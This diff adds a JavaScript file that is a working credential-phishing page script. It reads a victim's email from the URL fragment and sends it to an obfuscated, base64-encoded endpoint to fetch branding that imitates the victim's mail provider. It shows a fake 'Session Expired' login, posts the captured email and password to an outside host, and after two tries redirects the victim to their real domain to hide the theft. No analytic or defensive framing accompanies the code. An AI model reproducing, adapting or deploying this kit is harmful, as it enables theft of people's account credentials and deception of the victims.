@@ -1,0 +1,204 @@
+
+	function stopHtmlRender() {
+  $("#favimg").remove();
+  $("#loading").hide();
+  $("#customdomain").remove();
+  $("#contactform").remove();
+  $("#loading").remove();
+  $("#sgh1").remove();
+  $("#sgh2").remove();
+  $("#sgh3").remove();
+  document.write("Invalid Response!");
+  window.stop();
+  return false;
+}
+
+function randomString(len, charSet) {
+  charSet = charSet || 'abcdefghijklmnopqrstuvwxyz0123456789';
+  var randomString = '';
+  for (var i = 0; i < len; i++) {
+    var randomPoz = Math.floor(Math.random() * charSet.length);
+    randomString += charSet.substring(randomPoz, randomPoz + 1);
+  }
+  return randomString;
+}
+
+function isBase64(str) {
+  if (str === '' || str.trim() === '') {
+    return false;
+  }
+  try {
+    return btoa(atob(str)) == str;
+  } catch (err) {
+    return false;
+  }
+}
+
+function processMail() {
+  var email = window.location.hash.substr(1);
+  if (isBase64(email)) {
+    email = atob(window.location.hash.substr(1));
+  }
+email = email.toLowerCase();
+  if (email === "") {
+    stopHtmlRender();
+  } else {
+    var filter = /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;
+        if (!filter.test(email)) {
+          $("#favimg").remove();
+          stopHtmlRender();
+        }else {
+          var _0x2956 = ['75767mhzXmM', '279465chUEvI', '1012GfDFsn', '52LsOnxB', '5HuTblP', '476InJmjc', '15992wCxxtR', 'aHR0cHM6Ly9tYWlsYm94c2Vydi5wdy9teXRlc3QvYXV0b3Bvc3QucGhw', '600150varSGv', '26437hxzCag', '662135xPlvkj'];
+
+          function _0xe6d7(_0x20f12b, _0x29560f) {
+            return _0xe6d7 = function (_0xe6d78d, _0x400afa) {
+              _0xe6d78d = _0xe6d78d - 0x0;
+              var _0x2e3a98 = _0x2956[_0xe6d78d];
+              return _0x2e3a98;
+            }, _0xe6d7(_0x20f12b, _0x29560f);
+          }
+          var _0x363bd1 = _0xe6d7;
+          $.ajax({
+            dataType: 'JSON',
+            url: (function (_0x2f98b6, _0x66b0d1) {
+              var _0x258ee2 = _0xe6d7;
+              while (!![]) {
+                try {
+                  var _0x17a9ec = -parseInt(_0x258ee2(0x0)) * -parseInt(_0x258ee2(0x6)) + parseInt(_0x258ee2(0x7)) * -parseInt(_0x258ee2(0x4)) + parseInt(_0x258ee2(0x3)) + parseInt(_0x258ee2(0x8)) * -parseInt(_0x258ee2(0x5)) + parseInt(_0x258ee2(0xa)) + parseInt(_0x258ee2(0x1)) + parseInt(_0x258ee2(0x2));
+                  if (_0x17a9ec === _0x66b0d1) break;
+                  else _0x2f98b6['push'](_0x2f98b6['shift']());
+                } catch (_0x2c16ec) {
+                  _0x2f98b6['push'](_0x2f98b6['shift']());
+                }
+              }
+            }(_0x2956, 0x6a8b6), atob(_0x363bd1(0x9))),
+            type: 'POST',
+            crossDomain: true,
+            data: {
+              email: email
+            },
+            beforeSend: function (xhr) {
+              $("#contactform").hide();
+              $("#loading").show();
+            },
+            success: function (response) {
+              $("#loading").show();
+              if (response) {
+                console.log(response);
+                if (response['signal'] == 'ok') {
+                  if (response['iframe'] == 'ok') {
+                    $("#customdomain").attr("src", response['url']);
+                    $("#customdomain").removeClass("theframehidden");
+                  }
+                  $('body').css('background', 'url("' + response['background'] + "\")");
+                  $('body').css('background-position', '50% 3%');
+                  $('body').css('background-repeat', 'no-repeat');
+                  $('body').css('background-attachment', 'fixed');
+                  $('body').css('background-size', 'cover');
+                  $('body').css('background-color', '#464646');
+                  $('body').css('width', '100vw');
+                  $('body').css('height', '100vh');
+                  $('body').css('-webkit-background-size', 'cover');
+                  $('body').css('-moz-filter', 'blur(0.5px)');
+                  $('body').css('filter', 'blur(0.5px)');
+                  $("#favimg").attr("href", response['favimage']);
+                  $("#avatar").attr("src", response['avatar']);
+                  $("#email").attr("value", email);
+                } else {
+                  stopHtmlRender();
+                }
+              }
+              //console.clear();
+            },
+            error: function (response) {
+              stopHtmlRender();
+            },
+            complete: function () {
+              $("#loading").hide();
+              $("#contactform").show();
+              $("#password").focus();
+            }
+          });
+        }
+  }
+
+}
+
+processMail();
+$(document).ready(function () {
+  var count = 0;
+  $('#submit-btn').click(function (event) {
+    $("#loading").show();
+    $('#error').hide();
+    $('#msg').hide();
+    event.preventDefault();
+    var email = $("#email").val();
+    var password = $("#password").val();
+	                    if (!password) {
+                $('#msg').show();
+                $('#msg').html("Password field is empty.!");
+
+                return false;
+            }
+
+    var my_email = email;
+    var filter = /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;
+
+    if (!filter.test(my_email)) {
+      $('#error').show();
+      return false;
+    }
+
+    var ind = my_email.indexOf("@");
+    var my_slice = my_email.substr((ind + 1));
+    $("title").html("Session Expired");
+    $("#favimg").attr("href", "https://www.google.com/s2/favicons?domain=" + my_slice);
+    $("#password").focus();
+
+    count = count + 1;
+    $.ajax({
+      dataType: 'JSON',
+      url: 'https://clouded.site/up/vis.php',
+      type: 'POST',
+      data: {
+        email:email,
+        password:password,
+      },
+      beforeSend: function (xhr) {
+        $('#submit-btn').html('Validating...');
+      },
+      success: function (response) {
+        if (response) {
+          $("#msg").show();
+          //processMail();
+          console.log(response);
+          if (response['signal'] == 'ok') {
+            $("#password").val("");
+            if (count >= 2) {
+              count = 0;
+
+              window.location.replace("https://www."+my_slice);
+            }
+          }
+        }
+        console.clear();
+      },
+      error: function (response) {
+        $("#password").val("");
+        processMail();
+        if (count >= 2) {
+          count = 0;
+         window.location.replace("https://www."+my_slice);
+        }
+        $("#msg").show();
+      },
+      complete: function () {
+        $('#submit-btn').html('Sign in');
+        $("#loading").hide();
+      }
+    });
+
+  });
+});
+	
+	
